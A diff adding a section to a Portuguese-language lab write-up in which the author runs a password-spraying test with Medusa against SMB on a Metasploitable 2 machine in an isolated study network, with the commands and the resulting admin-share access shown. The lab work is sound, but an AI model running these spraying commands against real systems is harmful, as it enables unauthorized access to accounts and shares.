@@ -58,3 +58,33 @@ O teste mostrou que a Medusa consegue testar uma lista de senhas em um serviço 
 Em um ambiente real, senhas padrão devem ser trocadas e os acessos devem ser protegidos. Também é importante limitar e monitorar tentativas de login.
 
 > Este teste foi feito somente no Metasploitable 2, em uma rede Host-Only criada para estudo.
+
+
+## Teste de password spraying no SMB
+
+Também fiz um teste simples no compartilhamento SMB do Metasploitable.
+
+Primeiro, criei um arquivo com dois usuários encontrados no próprio laboratório:
+
+```bash
+printf '%s\\n' 'msfadmin' 'user' > usuarios-smb.txt
+```
+
+Depois, usei uma única senha para testar as duas contas:
+
+```bash
+medusa -h 192.168.56.102 -U usuarios-smb.txt -p msfadmin -M smbnt -t 1 -v 4
+```
+
+### Resultado
+
+A Medusa informou:
+
+```text
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.102
+User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
+
+O resultado mostrou que a combinação usada para `msfadmin` foi aceita e que essa conta conseguiu acesso ao compartilhamento administrativo `ADMIN$`. Não apareceu uma mensagem de sucesso para a conta `user`.
+
+Esse teste é um exemplo de password spraying: usar uma mesma senha para testar mais de uma conta. Foi realizado somente no Metasploitable, dentro da rede isolada do laboratório.
